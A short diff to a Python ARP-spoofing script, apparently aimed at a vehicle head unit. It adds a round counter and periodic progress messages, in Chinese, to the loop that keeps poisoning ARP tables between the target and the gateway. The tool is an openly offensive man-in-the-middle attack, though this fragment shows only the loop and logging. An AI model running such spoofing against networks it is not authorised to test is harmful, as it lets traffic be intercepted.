@@ -107,9 +107,14 @@ def main():
     signal.signal(signal.SIGTERM, handler)
 
     print("[arp] 开始 ARP 欺骗（Ctrl+C 停止并自动恢复）...")
+    rounds = 0
     try:
         while running:
             spoof(args.target, target_mac, args.gateway, gateway_mac, args.iface)
+            rounds += 1
+            if rounds % 10 == 0:
+                print(f"[arp] 已发送 {rounds} 轮欺骗（{int(rounds * args.interval)}s），"
+                      f"车机 {args.target} -> 本机 MAC {get_mac_local(args.iface)}", flush=True)
             time.sleep(args.interval)
     finally:
         print("[arp] 恢复 ARP 表...")
